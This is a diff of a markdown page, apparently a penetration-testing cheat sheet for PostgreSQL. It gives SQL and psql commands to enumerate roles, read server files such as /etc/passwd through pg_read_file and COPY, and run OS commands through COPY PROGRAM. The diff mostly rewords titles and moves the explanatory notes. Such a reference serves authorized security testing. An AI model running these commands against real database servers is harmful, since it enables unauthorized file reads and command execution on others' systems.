@@ -1,6 +1,6 @@
 ---
-title: "PostgreSQL Cheat Sheet: Enumeration, Access and Attack Paths"
-description: "Enumerate PostgreSQL roles and data, then check server-file and server-program privileges before attempting file access or command execution."
+title: "PostgreSQL Cheat Sheet: Roles, File Access and COPY PROGRAM"
+description: "PostgreSQL roles, database queries, server-file access and command execution with COPY PROGRAM."
 icon: database
 layout:
   width: default
@@ -19,23 +19,18 @@ layout:
 ---
 # PostgreSQL
 
-**Default ports:** 5432/TCP; configurable
+<p><i class="fa-database" style="color:blue;">:database:</i> <strong>5432/TCP</strong></p>
 
-Enumerate PostgreSQL roles and data, then check server-file and server-program privileges before attempting file access or command execution.
+**Port details:** 5432/TCP; configurable
 
 ## Quick start
 
-{% code title="Bash variables" overflow="wrap" %}
+{% code title="Connect to an existing database with a password prompt" overflow="wrap" %}
 ```bash
 TARGET=192.0.2.10
 PORT=5432
 USER=analyst
-```
-{% endcode %}
 
-
-{% code title="Connect to an existing database with a password prompt" overflow="wrap" %}
-```bash
 psql "host=$TARGET port=$PORT user=$USER dbname=postgres" -W
 ```
 {% endcode %}
@@ -44,6 +39,8 @@ psql "host=$TARGET port=$PORT user=$USER dbname=postgres" -W
 <details open>
 
 <summary>Identity, roles and database contents</summary>
+
+Superusers may have capabilities without explicit role membership. Inheritance, SET ROLE and direct function grants also affect effective permissions.
 
 {% code title="psql console: list databases, roles and tables" overflow="wrap" %}
 ```text
@@ -55,7 +52,6 @@ psql "host=$TARGET port=$PORT user=$USER dbname=postgres" -W
 ```
 {% endcode %}
 
-
 {% code title="SQL: inspect identity and dangerous role membership" overflow="wrap" %}
 ```sql
 SELECT version(), current_user, session_user;
@@ -65,21 +61,19 @@ SELECT pg_has_role(current_user, 'pg_read_server_files', 'MEMBER') AS file_read,
 ```
 {% endcode %}
 
-
-Superusers can perform these operations without explicit role membership. `MEMBER` reports membership, while inheritance, SET ROLE and explicit function grants can affect effective access.
-
 </details>
 
 <details open>
 
 <summary>Read files from the database server</summary>
 
+Server-file reads require applicable privileges, function rights, an allowed path and OS access. SQL COPY reads on the server; psql `\copy` reads on the client. COPY parses data and is not an arbitrary binary-file reader.
+
 {% code title="SQL: read a bounded part of a text file" overflow="wrap" %}
 ```sql
 SELECT pg_read_file('/etc/passwd', 0, 4096);
 ```
 {% endcode %}
-
 
 {% code title="SQL: alternate file read through COPY" overflow="wrap" %}
 ```sql
@@ -90,14 +84,13 @@ DROP TABLE audit_file;
 ```
 {% endcode %}
 
-
-Arbitrary server-file access needs suitable privileges and OS read access. `pg_read_file` also has function-execution and path restrictions. COPY reads server-side; psql `\copy` reads from the client. COPY parses a data format, so it is unsuitable for arbitrary binary files.
-
 </details>
 
 <details open>
 
 <summary>Command execution with COPY PROGRAM</summary>
+
+COPY PROGRAM needs superuser or effective pg_execute_server_program rights plus table permissions. It runs as the database OS account. Adapt `id` to the server OS and drop only this temporary test table.
 
 {% code title="SQL: run id and retrieve its output" overflow="wrap" %}
 ```sql
@@ -107,9 +100,6 @@ SELECT * FROM audit_exec;
 DROP TABLE audit_exec;
 ```
 {% endcode %}
-
-
-Requires superuser or effective `pg_execute_server_program` privileges and table permissions. The command runs on the database host as its OS service account. This Linux proof mirrors the Toolbox technique; adapt the command to the server OS. DROP only the temporary table created for this check.
 
 </details>
 
